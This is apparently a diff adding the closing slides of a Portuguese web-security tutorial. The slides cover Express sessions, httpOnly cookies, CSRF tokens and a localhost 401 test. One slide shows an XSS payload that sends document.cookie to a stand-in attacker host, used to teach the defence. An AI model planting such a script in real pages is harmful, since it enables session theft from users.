+            <p><strong>Teste de invasão:</strong> sem cookie nenhum, tente cadastrar um agente pelo terminal:</p>
+            <div class="code-block">
+                <span class="code-label">terminal</span>
+                <pre><code class="language-bash">curl -i -X POST http://localhost:3000/agentes -d "nome=Invasor"</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p class="hint">Esperado: <code>HTTP/1.1 401 Unauthorized</code>. No PowerShell use <code>curl.exe</code> em vez de <code>curl</code>.</p>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip chip-danger">Segurança</span>
+            <h2>Por que httpOnly? Um ataque XSS</h2>
+            <p>Imagine que um usuário malicioso conseguiu salvar este "comentário" em alguma página do site:</p>
+            <div class="code-block">
+                <span class="code-label">conteúdo malicioso</span>
+                <pre><code class="language-html">&lt;script&gt;
+    fetch("https://atacante.com/roubo?c=" + document.cookie)
+&lt;/script&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Se esse script rodar, ele envia os cookies da vítima para o atacante, que poderia usar o <code>connect.sid</code> para se passar por ela.</p>
+            <p><strong>Experimento:</strong> logado, abra o console (<kbd>F12</kbd> → Console) e digite <code>document.cookie</code>.</p>
+            <ul>
+                <li>Com <code>httpOnly: true</code>: o <code>connect.sid</code> <strong>não aparece</strong>.</li>
+                <li>Mude para <code>httpOnly: false</code>, reinicie, logue de novo e repita. Agora aparece! (Volte para <code>true</code>.)</li>
+            </ul>
+            <details>
+                <summary>💡 Então httpOnly resolve o XSS?</summary>
+                <p>Não. Ele impede o <em>roubo do cookie</em>, mas o script ainda pode agir na página em nome da vítima. A defesa principal é sempre exibir dados de usuários com <code>&lt;%= %&gt;</code> (que escapa o HTML), nunca com <code>&lt;%- %&gt;</code>.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip chip-danger">Extra · Segurança</span>
+            <h2>Token CSRF no formulário de login</h2>
+            <p>CSRF é quando outro site faz o <em>seu</em> navegador enviar um formulário para a agência. O <code>sameSite: "lax"</code> já ajuda; um <strong>token CSRF</strong> é uma segunda camada: um número aleatório que só a nossa página conhece.</p>
+            <div class="code-block">
+                <span class="code-label">src/index.js</span>
+                <pre><code class="language-javascript">const crypto = require("crypto");
+
+function novoCsrfToken(req) {
+    req.session.csrfToken = crypto.randomBytes(32).toString("hex");
+    return req.session.csrfToken;
+}
+
+app.get("/login", (req, res) =&gt; {
+    res.render("login", { erro: null, csrfToken: novoCsrfToken(req) });
+});
+
+app.post("/login", async (req, res) =&gt; {
+    const tokenDaSessao = req.session.csrfToken;
+    if (!tokenDaSessao || req.body.csrfToken !== tokenDaSessao) {
+        return res.status(403).send("Token CSRF inválido.");
+    }
+    // ... resto igual. Ao renderizar o erro, gere um token novo:
+    // res.status(401).render("login", { erro: "...", csrfToken: novoCsrfToken(req) });
+});</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <div class="code-block">
+                <span class="code-label">src/views/login.ejs (dentro do form de login)</span>
+                <pre><code class="language-html">&lt;input type="hidden" name="csrfToken" value="&lt;%= csrfToken %&gt;"&gt;</code></pre>
+                <button class="copy-btn">Copiar</button>
+            </div>
+            <details>
+                <summary>⚠️ Por que o <code>!tokenDaSessao</code>?</summary>
+                <p>Se alguém enviar o POST sem ter passado pelo GET, os dois lados seriam <code>undefined</code> — e <code>undefined !== undefined</code> é <code>false</code>, ou seja, a verificação passaria! Também lembre de enviar <code>csrfToken</code> em <em>todo</em> <code>render("login", ...)</code>, inclusive no <code>POST /usuarios</code>, senão a view quebra.</p>
+            </details>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner">
+            <span class="step-chip">Desafios</span>
+            <h2>Vá além</h2>
+            <div class="card-grid">
+                <div class="card"><strong>🕒 Último login</strong>Ao logar, faça <code>UPDATE usuarios SET ultimo_login = NOW()</code> e mostre a data na barra do usuário.</div>
+                <div class="card"><strong>↩️ Redirecionar</strong>Em vez de 401 em texto, faça o <code>requireLogin</code> redirecionar para <code>/login</code> com uma mensagem.</div>
+                <div class="card"><strong>💾 Sessão no Postgres</strong>Use <code>connect-pg-simple</code> para que as sessões sobrevivam ao reinício do servidor.</div>
+                <div class="card"><strong>🧾 Quem cadastrou?</strong>Adicione <code>criado_por</code> em <code>agentes</code> usando <code>req.session.usuarioId</code>.</div>
+                <div class="card"><strong>🚦 Força bruta</strong>Limite tentativas de login por IP com <code>express-rate-limit</code>.</div>
+                <div class="card"><strong>🧑‍✈️ Perfis</strong>Coluna <code>papel</code> (agente/comandante): só comandantes podem excluir missões.</div>
+            </div>
+        </div>
+    </section>
+
+    <section class="slide">
+        <div class="slide-inner" style="text-align:center;">
+            <span class="step-chip chip-success">Conclusão</span>
+            <h2>Crachá emitido 🐹🔐</h2>
+            <p>A agência agora sabe quem é quem — sem guardar uma única senha em texto.</p>
+            <ul class="checklist" style="text-align:left; display:inline-block;">
+                <li>HTTP é stateless; o cookie carrega só o ID da sessão</li>
+                <li>Os dados do usuário ficam na sessão, no servidor</li>
+                <li>Senhas viram hash com bcrypt e são conferidas com <code>compare</code></li>
+                <li><code>regenerate()</code> no login, <code>destroy()</code> no logout</li>
+                <li>Middleware <code>requireLogin</code> protege as rotas no servidor</li>
+                <li><code>httpOnly</code>, <code>sameSite</code> e token CSRF como camadas extras</li>
+            </ul>
+        </div>
+    </section>
+
+</div>
+
+<div class="controls">
+    <button id="prevBtn">← Anterior</button>
+    <span id="counter">1 / 21</span>
+    <button id="nextBtn">Próximo →</button>
+</div>
+
+<script>
+    const slides = document.querySelectorAll('.slide');
+    const total = slides.length;
+    let current = 0;
+
+    const stepList = document.getElementById('stepList');
+    slides.forEach((slide, i) => {
+        const label = slide.querySelector('h1, h2')?.textContent.trim() || `Slide ${i + 1}`;
+        const li = document.createElement('li');
+        li.textContent = `${i + 1}. ${label}`;
+        li.addEventListener('click', () => { goTo(i); closeMenu(); });
+        stepList.appendChild(li);
+    });
+
+    function goTo(index) {
+        if (index < 0 || index >= total) return;
+        slides[current].classList.remove('active');
+        current = index;
+        slides[current].classList.add('active');
+        updateUI();
+    }
+    function next() { goTo(current + 1); }
+    function prev() { goTo(current - 1); }
+
+    function updateUI() {
+        document.getElementById('counter').textContent = `${current + 1} / ${total}`;
+        document.getElementById('progressFill').style.width = `${((current + 1) / total) * 100}%`;
+        document.querySelectorAll('#stepList li').forEach((li, i) => {
+            li.classList.toggle('current', i === current);
+        });
+        document.getElementById('prevBtn').disabled = current === 0;
+        document.getElementById('nextBtn').disabled = current === total - 1;
+    }
+
+    document.getElementById('nextBtn').addEventListener('click', next);
+    document.getElementById('prevBtn').addEventListener('click', prev);
+
+    document.addEventListener('keydown', (e) => {
+        const menu = document.getElementById('stepMenu');
+        if (e.key === 'ArrowRight' || e.key === ' ') { e.preventDefault(); next(); }
+        else if (e.key === 'ArrowLeft') prev();
+        else if (e.key === 'Escape') menu.classList.remove('open');
+    });
+
+    function toggleMenu() { document.getElementById('stepMenu').classList.toggle('open'); }
+    document.getElementById('menuToggle').addEventListener('click', toggleMenu);
+    function closeMenu() { document.getElementById('stepMenu').classList.remove('open'); }
+
+    document.querySelectorAll('.copy-btn').forEach(btn => {
+        btn.addEventListener('click', () => {
+            const code = btn.parentElement.querySelector('code').innerText;
+            navigator.clipboard.writeText(code).then(() => {
+                const original = btn.textContent;
+                btn.textContent = 'Copiado!';
+                setTimeout(() => btn.textContent = original, 1400);
+            });
+        });
+    });
+
+    if (window.hljs) hljs.highlightAll();
+    updateUI();
+</script>
+
+</body>
+</html>
